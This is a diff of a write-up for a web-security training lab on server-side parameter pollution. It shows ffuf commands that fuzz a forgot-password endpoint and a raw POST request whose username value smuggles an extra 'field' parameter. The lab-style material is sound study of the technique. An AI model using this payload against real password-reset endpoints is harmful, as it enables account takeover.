@@ -78,29 +78,34 @@ To solve the lab, log in as the `administrator` and delete `carlos`.
         ```sh
         echo "https://uuid.web-security-academy.net/" | hakrawler | sort -u
         ```
-    2. **[Server-side variable names](https://github.com/antichown/burp-payloads/blob/master/Server-side%20variable%20names.pay)** payload.
-    3. **`x4`** to export a raw_request to a designated file.
-    4. find out value for `field`
+    2. Notice an interesting endpoint `/forgot-password`, which otherwise could be found by exploring the application.
+    3. Try SSPP the data of the POST request of `/forgot-password` endpoint. Quick way to URL encode characters.
+        ```sh
+        echo -n "=" | jq -sRr @uri
+        ```
+    5. **`x4`** to export a raw_request to a designated file, to FUZZ.
+    6. Using **[Server-side variable names](https://github.com/antichown/burp-payloads/blob/master/Server-side%20variable%20names.pay)** payload, find out the value for `field`.
         ```sh
         ffuf -request request.txt -w serversidevariablenames.txt -u https://uuid.web-security-academy.net/forgot-password -c
         ```
+        Raw request
         ```
         POST https://uuid.web-security-academy.net/forgot-password HTTP/2.0
         user-agent: Mozilla/5.0 (Macintosh; Intel Mac OS X 10.15; rv:130.0) Gecko/20100101 Firefox/130.0
         accept: */*
         accept-language: en-US,en;q=0.5
         accept-encoding: gzip, deflate, br, zstd
-        referer: https://uuid.web-security-academy.net/forgot-password          
-        content-type: x-www-form-urlencoded                                     
-        content-length: 73                                                      
-        origin: https://uuid.web-security-academy.net                           
-        cookie: session=bx0O0PYLOGi1GC6qvityfzVv7Ex3VCdC                        
-        sec-fetch-dest: empty                                                   
-        sec-fetch-mode: cors                                                    
-        sec-fetch-site: same-origin                                             
-        priority: u=0                                                           
-        te: trailers                                                            
-                                                                                
+        referer: https://uuid.web-security-academy.net/forgot-password
+        content-type: x-www-form-urlencoded
+        content-length: 73
+        origin: https://uuid.web-security-academy.net
+        cookie: session=bx0O0PYLOGi1GC6qvityfzVv7Ex3VCdC
+        sec-fetch-dest: empty
+        sec-fetch-mode: cors
+        sec-fetch-site: same-origin
+        priority: u=0
+        te: trailers
+
         csrf=YCtubTgoFPyal8fAO0kXNuKC90RZvtTi&username=administrator%26field=FUZZ%23
                                                                                ^
                                                                                |
